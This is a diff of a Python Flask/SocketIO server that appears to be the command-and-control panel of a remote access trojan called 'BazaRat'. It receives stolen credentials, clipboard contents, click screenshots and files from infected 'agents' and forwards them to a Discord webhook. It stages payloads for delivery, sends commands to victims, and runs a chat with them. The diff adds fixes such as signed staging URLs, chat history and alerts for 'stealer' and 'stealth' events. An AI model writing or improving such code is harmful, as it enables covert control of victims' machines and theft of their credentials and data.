@@ -4,8 +4,7 @@ Flask + Flask-SocketIO, деплой на Render.
 Все уведомления — только в Discord Webhook.
 """
 
-import eventlet
-eventlet.monkey_patch()  # ОБЯЗАТЕЛЬНО ДО ВСЕХ ИМПОРТОВ
+# FIX #3: eventlet удалён — SocketIO работает в threading-режиме без monkey_patch
 
 import os
 import io
@@ -50,6 +49,8 @@ MAX_LOGS_PER_AGENT = 4000
 DISCORD_FILE_MB = int(os.environ.get("DISCORD_FILE_MB", "8"))
 CLICK_DISCORD_EVERY = int(os.environ.get("CLICK_DISCORD_EVERY", "60"))
 
+ONLINE_WINDOW = 120          # FIX #7: единый порог онлайна (секунды)
+
 logging.basicConfig(
     level=logging.INFO,
     format="%(asctime)s | %(levelname)-7s | %(message)s",
@@ -72,7 +73,6 @@ _db_lock = threading.RLock()
 
 @contextmanager
 def conn():
-    """Свежее соединение на операцию — безопасно для потоков."""
     c = sqlite3.connect(DB_PATH, timeout=25, check_same_thread=False)
     c.row_factory = sqlite3.Row
     try:
@@ -119,8 +119,17 @@ def init_db():
                 online  INTEGER,
                 total   INTEGER
             );
+            CREATE TABLE IF NOT EXISTS chat_messages (
+                id      INTEGER PRIMARY KEY AUTOINCREMENT,
+                hwid    TEXT,
+                ts      REAL,
+                who     TEXT,
+                text    TEXT,
+                url     TEXT
+            );
             CREATE INDEX IF NOT EXISTS idx_logs_hwid ON logs(hwid, id);
             CREATE INDEX IF NOT EXISTS idx_stats_ts ON online_stats(ts);
+            CREATE INDEX IF NOT EXISTS idx_chat_hwid ON chat_messages(hwid, id);
             """
         )
 
@@ -136,7 +145,6 @@ def fmt_ts(ts) -> str:
 
 
 def db_log(hwid: str, text: str, level: str = "info"):
-    """Лог в базу + трансляция в панель."""
     try:
         with conn() as c:
             c.execute(
@@ -167,11 +175,11 @@ def touch_agent(hwid: str, online: int = 1):
 
 
 def snapshot_stats():
-    """Снимок онлайна для графика 24ч."""
     try:
         with conn() as c:
             online = c.execute(
-                "SELECT COUNT(*) FROM agents WHERE online=1 AND last_seen>?", (now() - 120,)
+                "SELECT COUNT(*) FROM agents WHERE online=1 AND last_seen>?",
+                (now() - ONLINE_WINDOW,),
             ).fetchone()[0]
             total = c.execute("SELECT COUNT(*) FROM agents").fetchone()[0]
             c.execute("INSERT INTO online_stats (ts, online, total) VALUES (?,?,?)",
@@ -207,11 +215,6 @@ def _embed(title: str, desc: str = "", color: int = COLOR_INFO, fields: list = N
 def send_discord_embed(title: str, desc: str = "", color: int = COLOR_INFO,
                        fields: list = None, files: list = None,
                        content: str = None) -> bool:
-    """
-    Асинхронно отправляет эмбед в Discord Webhook.
-    files: [("file", ("name.ext", bytes))] — до 8 штук, каждый до DISCORD_FILE_MB.
-    Возвращает False, если вебхук не настроен.
-    """
     if not WEBHOOK_URL:
         return False
 
@@ -269,7 +272,6 @@ def notify_creds(hwid: str, hostname: str, kind: str, count: int, sample: str = 
 
 
 def notify_important(hwid: str, hostname: str, text: str, level: str = "info"):
-    """Важные события (stealth, ошибки, exec)."""
     color = {"err": COLOR_ERR, "warn": COLOR_WARN, "ok": COLOR_OK}.get(level, COLOR_INFO)
     send_discord_embed(
         f"⚙️ {text[:180]}",
@@ -349,6 +351,11 @@ def agent_hostname(hwid: str) -> str:
         return "?"
 
 
+def staged_token(name: str) -> str:
+    """FIX #4: HMAC-подпись имени файла для /staged/<token>/<name>."""
+    return hmac.new(SECRET_KEY.encode(), name.encode(), "sha256").hexdigest()[:16]
+
+
 # ── HTTP ────────────────────────────────────────────────────────────────────
 
 @app.route("/health")
@@ -361,8 +368,11 @@ def index():
     return send_from_directory(os.path.join(BASE_DIR, "templates"), "panel.html")
 
 
-@app.route("/staged/<path:name>")
-def staged(name):
+@app.route("/staged/<token>/<path:name>")
+def staged(token, name):
+    # FIX #4: проверка подписи — без токена 403
+    if not hmac.compare_digest(token, staged_token(name)):
+        abort(403)
     return send_from_directory(STAGE_DIR, name)
 
 
@@ -399,7 +409,8 @@ def api_agents():
 
     out = []
     for r in rows:
-        online = r["online"] and (now() - (r["last_seen"] or 0) < 90)
+        # FIX #7: порог ONLINE_WINDOW совпадает со snapshot_stats и watchdog
+        online = r["online"] and (now() - (r["last_seen"] or 0) < ONLINE_WINDOW)
         out.append({
             "hwid": r["hwid"],
             "hostname": r["hostname"],
@@ -429,9 +440,24 @@ def api_logs(hwid):
     ])
 
 
+@app.route("/api/chat/<hwid>")
+def api_chat(hwid):
+    """История чата по устройству — для восстановления при переключении."""
+    if not panel_token_ok():
+        return jsonify(ok=False, error="unauthorized"), 401
+    with conn() as c:
+        rows = c.execute(
+            "SELECT who, text, url, ts FROM chat_messages WHERE hwid=? ORDER BY id DESC LIMIT 300",
+            (hwid,),
+        ).fetchall()
+    return jsonify(ok=True, messages=[
+        {"who": r["who"], "text": r["text"], "url": r["url"], "ts": fmt_ts(r["ts"])}
+        for r in reversed(rows)
+    ])
+
+
 @app.route("/api/stats24h")
 def api_stats24h():
-    """График онлайна: 24 часовых бакета."""
     if not panel_token_ok():
         return jsonify(ok=False, error="unauthorized"), 401
 
@@ -458,7 +484,6 @@ def api_stats24h():
 
 @app.route("/api/dump/<hwid>", methods=["POST"])
 def api_dump(hwid):
-    """Собирает логи, команды и файлы агента в ZIP и шлёт в Discord."""
     if not panel_token_ok():
         return jsonify(ok=False, error="unauthorized"), 401
 
@@ -557,7 +582,6 @@ def api_agent_note(hwid):
 
 @app.route("/api/upload", methods=["POST"])
 def api_upload():
-    """Приём файлов от агента и пересылка в Discord."""
     if not check_agent_key(request.headers.get("X-Agent-Key", "")):
         return jsonify(ok=False, error="bad agent key"), 403
 
@@ -588,7 +612,6 @@ def api_upload():
 
 @app.route("/api/stage", methods=["POST"])
 def api_stage():
-    """Панель заливает файл на сервер -> получает URL для доставки агенту."""
     if not panel_token_ok():
         return jsonify(ok=False, error="unauthorized"), 401
     f = request.files.get("file")
@@ -602,7 +625,8 @@ def api_stage():
 
     host = request.headers.get("X-Forwarded-Host") or request.host
     scheme = request.headers.get("X-Forwarded-Proto", request.scheme)
-    url = f"{scheme}://{host}/staged/{name}"
+    # FIX #4: URL содержит HMAC-подпись, без неё /staged отдаёт 403
+    url = f"{scheme}://{host}/staged/{staged_token(name)}/{name}"
     log.info("staged %s (%s b)", name, size)
     return jsonify(ok=True, url=url, name=f.filename, size=size)
 
@@ -709,7 +733,6 @@ def on_screen(data):
 
 @socketio.on("click_batch")
 def on_click_batch(data):
-    """Пачка Click-Screenshot'ов (раз в 10 с)."""
     data = data or {}
     hwid = data.get("hwid", "?")
     shots = data.get("shots") or []
@@ -720,7 +743,6 @@ def on_click_batch(data):
     socketio.emit("click_batch", data, to="panel")
     db_log(hwid, f"🖱 Click-Screenshot: {len(shots)} снимков", "click")
 
-    # в Discord не чаще раза в CLICK_DISCORD_EVERY секунд
     with _state_lock:
         last = _last_click_post.get(hwid, 0)
         if now() - last < CLICK_DISCORD_EVERY:
@@ -771,14 +793,21 @@ def on_creds(data):
 
 @socketio.on("agent_log")
 def on_agent_log(data):
+    # FIX #8: stealth-уведомления доходят в Discord — убрано двойное условие
     data = data or {}
     level = data.get("level", "info")
-    db_log(data.get("hwid", "?"), data.get("text", ""), level)
+    hwid = data.get("hwid", "?")
+    text = data.get("text", "")
+    db_log(hwid, text, level)
 
-    if level in ("warn", "err") or "[stealth]" in str(data.get("text", "")):
-        if data.get("level") in ("warn", "err"):
-            notify_important(data.get("hwid", "?"), agent_hostname(data.get("hwid", "?")),
-                             data.get("text", ""), level)
+    important = (
+        level in ("warn", "err")
+        or "[stealth]" in text
+        or "[stealer]" in text
+        or "stealth-набор" in text
+    )
+    if important:
+        notify_important(hwid, agent_hostname(hwid), text, level)
 
 
 @socketio.on("agent_result")
@@ -806,11 +835,29 @@ def on_clipboard(data):
 @socketio.on("chat")
 def on_chat(data):
     data = data or {}
+    hwid = data.get("hwid", "?")
+    text = data.get("text", "")
+    url = data.get("url", "")
+    is_file = bool(data.get("file"))
+
     socketio.emit("chat", data, to="panel")
-    label = data.get("text", "")
-    if data.get("file"):
-        label = f"📎 {label}"
-    db_log(data.get("hwid", "?"), f"💬 {label}", "chat")
+    label = f"📎 {text}" if is_file else text
+    db_log(hwid, f"💬 {label}", "chat")
+
+    # сохраняем историю чата
+    try:
+        with conn() as c:
+            c.execute(
+                "INSERT INTO chat_messages (hwid, ts, who, text, url) VALUES (?,?,?,?,?)",
+                (hwid, now(), "them", text, url),
+            )
+            c.execute(
+                "DELETE FROM chat_messages WHERE hwid=? AND id NOT IN "
+                "(SELECT id FROM chat_messages WHERE hwid=? ORDER BY id DESC LIMIT 300)",
+                (hwid, hwid),
+            )
+    except Exception as exc:
+        log.warning("chat persist: %s", exc)
 
 
 @socketio.on("subscribe")
@@ -851,6 +898,29 @@ def on_command(data):
         c.execute("INSERT INTO commands (hwid, action, args, ts) VALUES (?,?,?,?)",
                   (hwid, action, json.dumps(payload["args"], ensure_ascii=False), now()))
 
+    # панель отправляет сообщение в чат — сохраняем как "me"
+    if action == "chat:msg":
+        text = (payload["args"] or {}).get("text", "")
+        try:
+            with conn() as c:
+                c.execute(
+                    "INSERT INTO chat_messages (hwid, ts, who, text, url) VALUES (?,?,?,?,?)",
+                    (hwid, now(), "me", text, ""),
+                )
+        except Exception as exc:
+            log.warning("chat persist me: %s", exc)
+    elif action == "chat:file":
+        text = (payload["args"] or {}).get("name", "файл")
+        url = (payload["args"] or {}).get("url", "")
+        try:
+            with conn() as c:
+                c.execute(
+                    "INSERT INTO chat_messages (hwid, ts, who, text, url) VALUES (?,?,?,?,?)",
+                    (hwid, now(), "me", text, url),
+                )
+        except Exception as exc:
+            log.warning("chat persist file: %s", exc)
+
     socketio.emit("cmd", payload, to=hwid)
     emit("command_sent", {"hwid": hwid, "action": action, "task": task_id})
     db_log(hwid, f"→ {action} {payload['args']}", "cmd")
@@ -875,11 +945,11 @@ def on_broadcast(data):
 # ── фоновый watchdog ────────────────────────────────────────────────────────
 
 def watchdog():
-    """Оффлайн-метки, чистка токенов, снимки статистики, чистка стейджей."""
     tick = 0
     while True:
         try:
-            cutoff = now() - 120
+            # FIX #7: единый ONLINE_WINDOW
+            cutoff = now() - ONLINE_WINDOW
             with conn() as c:
                 c.execute("UPDATE agents SET online=0 WHERE online=1 AND last_seen<?", (cutoff,))
             with _state_lock:
@@ -916,6 +986,6 @@ snapshot_stats()
 threading.Thread(target=watchdog, daemon=True).start()
 
 if __name__ == "__main__":
-    log.info("BazaRat server on 0.0.0.0:%s (discord: %s)",
+    log.info("BazaRat server on 0.0.0.0:%s (discord: %s, eventlet: off)",
              PORT, "on" if WEBHOOK_URL else "off")
     socketio.run(app, host="0.0.0.0", port=PORT, allow_unsafe_werkzeug=True)
